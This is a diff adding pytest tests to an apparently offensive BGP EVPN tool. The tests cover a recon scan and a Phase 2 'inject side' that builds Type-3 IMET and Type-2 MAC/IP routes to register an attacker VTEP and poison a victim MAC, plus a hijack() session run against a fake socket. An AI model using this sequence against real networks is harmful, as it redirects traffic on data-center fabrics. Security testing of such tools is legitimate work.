@@ -220,6 +220,13 @@ def test_build_open_announces_evpn_capability():
     assert struct.pack("!HBB", evpn.AFI_L2VPN, 0, evpn.SAFI_EVPN) in msg
 
 
+def test_parse_open_hold_reads_negotiated_hold():
+    # build_open frames the message; strip the 19-byte header to get the body.
+    _, body = evpn.split_messages(evpn.build_open(65000, "10.0.0.1", hold_time=9))[0][0]
+    assert evpn.parse_open_hold(body) == 9
+    assert evpn.parse_open_hold(b"\x04\x00") is None
+
+
 def test_build_open_four_byte_asn_uses_as_trans():
     msg = evpn.build_open(4200000000, "10.0.0.66")
     _, my_as, _ = struct.unpack("!BHH", msg[19:24])
@@ -282,3 +289,145 @@ def test_scan_establishes_and_maps_overlay():
     assert fake.closed is True
     # We advertised nothing beyond OPEN + KEEPALIVE(s): no UPDATE sent.
     assert all(not s[16:19].endswith(bytes([evpn.BGP_UPDATE])) for s in fake.sent)
+
+
+# =============================================================================
+# Phase 2 -- the inject side (encoders + the Type-2 MAC hijack)
+#
+# The encoders are the exact mirror of the Phase-1 decoder, so the strongest
+# tests re-encode the SAME real FRR 10.7 bytes the decoder tests capture and
+# assert byte-for-byte equality -- a genuine round-trip, not a self-consistent
+# invention.
+# =============================================================================
+
+# --- RD / label / MAC encoding (mirror of the decoders) ----------------------
+
+def test_encode_rd_type1_matches_real_bytes():
+    assert evpn.encode_rd("10.0.0.1:2") == bytes.fromhex("00010a0000010002")
+
+
+def test_encode_rd_roundtrips_all_types():
+    for rd in ("10.0.0.1:2", "65000:100", "4200000000:7"):
+        assert evpn.decode_rd(evpn.encode_rd(rd)) == rd
+
+
+def test_encode_label_vni_direct():
+    assert evpn.encode_label(10100) == bytes.fromhex("002774")
+    assert evpn._decode_label(evpn.encode_label(10100)) == 10100
+
+
+def test_encode_mac_roundtrips():
+    assert evpn.encode_mac("aa:c1:ab:fa:da:4a") == bytes.fromhex("aac1abfada4a")
+
+
+# --- Type-2 / Type-3 NLRI encoding: byte-identical to captured FRR output ----
+
+def test_build_mac_only_nlri_matches_captured():
+    built = evpn.build_mac_ip_nlri("10.0.0.1:2", "aa:c1:ab:fa:da:4a", 10100)
+    assert built == _nlri(2, T2_MAC_ONLY)
+
+
+def test_build_mac_ip_v6_nlri_matches_captured():
+    built = evpn.build_mac_ip_nlri("10.0.0.1:2", "aa:c1:ab:fa:da:4a", 10100,
+                                   ip="fe80::a8c1:abff:fefa:da4a")
+    assert built == _nlri(2, T2_MAC_IP)
+
+
+def test_build_imet_nlri_matches_captured():
+    assert evpn.build_imet_nlri("10.0.0.1:2", "10.0.0.1") == _nlri(3, T3_IMET)
+
+
+def test_build_mac_ip_nlri_roundtrips_through_decoder():
+    built = evpn.build_mac_ip_nlri("10.0.0.2:5", "aa:bb:cc:dd:ee:ff", 20200,
+                                   ip="10.100.100.50")
+    r = evpn.parse_evpn_nlri(built)[0]
+    assert r["mac"] == "aa:bb:cc:dd:ee:ff"
+    assert r["ip"] == "10.100.100.50"
+    assert r["vni"] == 20200
+    assert r["rd"] == "10.0.0.2:5"
+
+
+# --- extended communities ----------------------------------------------------
+
+def test_ext_comm_route_target_auto_as_vni():
+    # AS 65000, VNI 10100 -> 2-octet-AS RT: 00 02 | fde8 | 00002774
+    assert evpn.ext_comm_route_target(65000, 10100) == \
+        bytes.fromhex("0002fde800002774")
+
+
+def test_ext_comm_encap_vxlan():
+    assert evpn.ext_comm_encap_vxlan() == bytes.fromhex("030c000000000008")
+
+
+def test_ext_comm_mac_mobility_sticky_and_seq():
+    assert evpn.ext_comm_mac_mobility(5, sticky=True) == \
+        bytes.fromhex("0600" + "01" + "00" + "00000005")
+    assert evpn.ext_comm_mac_mobility(5, sticky=False)[2] == 0x00
+
+
+# --- full UPDATE round-trip through the recon parser -------------------------
+
+def test_build_update_parses_back_as_reach_event():
+    nlri = evpn.build_mac_ip_nlri("10.0.0.66:2", "aa:c1:ab:fa:da:4a", 10100)
+    rt = evpn.ext_comm_route_target(65000, 10100)
+    msg = evpn.build_update("10.0.0.66", [nlri], ext_comms=(rt,))
+    # msg is a framed BGP message; strip the 19-byte header to get the body.
+    msgs, rem = evpn.split_messages(msg)
+    assert rem == b"" and len(msgs) == 1
+    mtype, body = msgs[0]
+    assert mtype == evpn.BGP_UPDATE
+    events = evpn.parse_update(body)
+    assert len(events) == 1
+    kind, nh, routes = events[0]
+    assert kind == "reach"
+    assert nh == "10.0.0.66"
+    assert routes[0]["mac"] == "aa:c1:ab:fa:da:4a"
+    assert routes[0]["vni"] == 10100
+
+
+def test_build_hijack_updates_announces_vtep_then_poisons_mac():
+    updates = evpn.build_hijack_updates(
+        "aa:c1:ab:74:14:83", "10.0.0.66", 10100, 65000, "10.0.0.66:2")
+    assert len(updates) == 2  # Type-3 IMET + Type-2 MAC
+
+    def _routes_of(framed):
+        (_mtype, body), _rem = evpn.split_messages(framed)[0][0], \
+            evpn.split_messages(framed)[1]
+        return evpn.parse_update(body)[0]
+
+    # first update is the Type-3 registering the attacker as a VTEP
+    assert _routes_of(updates[0])[2][0]["route_type"] == evpn.EVPN_RT_IMET
+    # last update is the MAC poison, next-hop the attacker VTEP
+    kind, nh, routes = _routes_of(updates[-1])
+    assert nh == "10.0.0.66"
+    assert routes[0]["route_type"] == evpn.EVPN_RT_MAC_IP
+    assert routes[0]["mac"] == "aa:c1:ab:74:14:83"
+
+
+def test_build_hijack_updates_no_vtep_announce_is_mac_only():
+    updates = evpn.build_hijack_updates(
+        "aa:c1:ab:74:14:83", "10.0.0.66", 10100, 65000, "10.0.0.66:2",
+        announce_vtep=False)
+    assert len(updates) == 1
+
+
+# --- hijack() session with an injected fake socket ---------------------------
+
+def test_hijack_establishes_then_injects_update():
+    peer_open = evpn.build_open(65000, "10.0.0.254")
+    keepalive = evpn.build_keepalive()
+    fake = _FakeSock([peer_open, keepalive, b""])
+
+    seen = []
+    result = evpn.hijack(
+        "10.0.0.254", 65000, "10.0.0.66", "aa:c1:ab:74:14:83", "10.0.0.66",
+        10100, duration=1, connect=lambda *a, **k: fake,
+        progress=lambda kind, obj: seen.append(kind))
+
+    assert result["established"] is True
+    assert result["advertised"] is True
+    assert result["updates_sent"] == 2
+    assert "advertised" in seen
+    assert fake.closed is True
+    # A real BGP UPDATE was put on the wire (unlike the receive-only scan).
+    assert any(s[16:19].endswith(bytes([evpn.BGP_UPDATE])) for s in fake.sent)
